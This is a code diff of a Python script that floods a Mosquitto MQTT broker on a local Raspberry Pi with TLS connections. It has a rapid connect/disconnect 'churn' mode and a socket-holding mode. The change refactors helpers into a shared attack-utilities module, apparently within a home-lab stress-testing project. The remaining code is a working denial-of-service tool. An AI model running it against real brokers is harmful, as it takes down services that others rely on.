@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """connection_exhaustion.py. Runs on Mac, targets Pi mosquitto.
 
-Vector 1/4: TLS connection exhaustion (MQTT 3.1.1).
+Attack 4/5: TLS connection exhaustion (MQTT 3.1.1).
 
 Two modes:
   CHURN (CHURN=True) - connect/disconnect as fast as possible from many
@@ -13,18 +13,17 @@ Two modes:
 Preflight: one MQTT 3.1.1 CONNACK check before the swarm starts.
 """
 
-import getpass
 import os
 import signal
-import ssl
 import sys
 import threading
 import time
 from multiprocessing import Event, Process
 from multiprocessing.synchronize import Event as EventType
-from typing import Any
 
 import paho.mqtt.client as mqtt
+
+from attacks.attacks_utils import get_password, make_client, preflight
 
 BROKER_IP        = "192.168.0.16"
 HOSTNAME         = "pi5mqttserver.local"
@@ -40,61 +39,13 @@ KEEPALIVE        = 3600                       # hold: high so sockets need no PI
 STATS_INTERVAL   = 5                          # seconds between per-process stats
 
 
-def get_password() -> str:
-    """Read the guest password from $MQTT_GUEST_PASSWORD, or prompt for it if unset."""
-    return os.environ.get("MQTT_GUEST_PASSWORD") or \
-        getpass.getpass(f"MQTT password for '{USER}': ")
-
-def make_client(cid: str, password: str) -> mqtt.Client:
-    """paho MQTT 3.1.1 client with TLS + auth."""
-    client = mqtt.Client(mqtt.CallbackAPIVersion.VERSION2,
-                         client_id=cid,
-                         clean_session=True,
-                         reconnect_on_failure=False)
-    client.username_pw_set(USER, password)
-    client.tls_set(ca_certs=CA_FILE, cert_reqs=ssl.CERT_REQUIRED)
-    return client
-
-def preflight(password: str) -> bool:
-    """Verify TLS + authentication (CONNACK) once before launching the swarm."""
-    state: dict[str, Any] = {"conn": None}
-    got = threading.Event()
-
-    def on_connect(client: mqtt.Client, userdata: Any, flags: Any, reason_code: Any, properties: Any) -> None:
-        state["conn"] = reason_code
-        got.set()
-
-    client = make_client("preflight", password)
-    client.on_connect = on_connect
-    try:
-        client.connect(HOSTNAME, PORT)
-    except Exception as e:
-        print(f"[preflight] FAILED to connect: {type(e).__name__}: {e}", file=sys.stderr, flush=True)
-        return False
-    client.loop_start()
-    try:
-        if not got.wait(10):
-            print("[preflight] no CONNACK within 10s", file=sys.stderr, flush=True)
-            return False
-        if state["conn"].is_failure:
-            print(f"[preflight] authentication REFUSED: {state['conn']}", file=sys.stderr, flush=True)
-            return False
-        print(f"[preflight] authenticated OK ({state['conn']}).", file=sys.stderr, flush=True)
-        return True
-    finally:
-        client.loop_stop()
-        try:
-            client.disconnect()
-        except Exception:
-            pass
-
 def _churn_worker(password: str, stop: EventType, stats: dict[str, int]) -> None:
     """One worker's job. Keeps connect -> disconnect new clients until stop is triggered"""
     while not stop.is_set():
         stats["attempts"] += 1
         client = None
         try:
-            client = make_client("", password)       # empty id -> broker assigns, no clash
+            client = make_client(USER, password, "", CA_FILE)       # empty id -> broker assigns, no clash
             client.connect(HOSTNAME, PORT, keepalive=10)
             stats["ok"] += 1
         except Exception:
@@ -135,7 +86,7 @@ def _run_hold(proc_index: int, password: str, stop: EventType) -> None:
         if stop.is_set():
             break
         try:
-            client = make_client("", password)
+            client = make_client(USER, password, "", CA_FILE)
             client.connect(HOSTNAME, PORT, keepalive=KEEPALIVE)
             clients.append(client)       # no loop: socket held, CONNACK left unread
         except Exception as e:
@@ -150,7 +101,7 @@ def _run_hold(proc_index: int, password: str, stop: EventType) -> None:
             pass
 
 def main() -> None:
-    password = get_password()
+    password = get_password(USER)
     per_proc = WORKERS_PER_PROC if CHURN else CONNS_PER_PROC
     total = PROCESSES * per_proc
     mode = "CHURN (handshake flood)" if CHURN else f"HOLD ({total} conns)"
@@ -161,7 +112,7 @@ def main() -> None:
     print(f" Fan-out  : {PROCESSES} procs x {per_proc}/proc = {total}", file=sys.stderr, flush=True)
     print("=" * 50, file=sys.stderr, flush=True)
 
-    if not preflight(password):
+    if not preflight(HOSTNAME, PORT, USER, password, CA_FILE):
         print("[ABORT] Fix network / cert / credentials.", file=sys.stderr, flush=True)
         sys.exit(1)
 
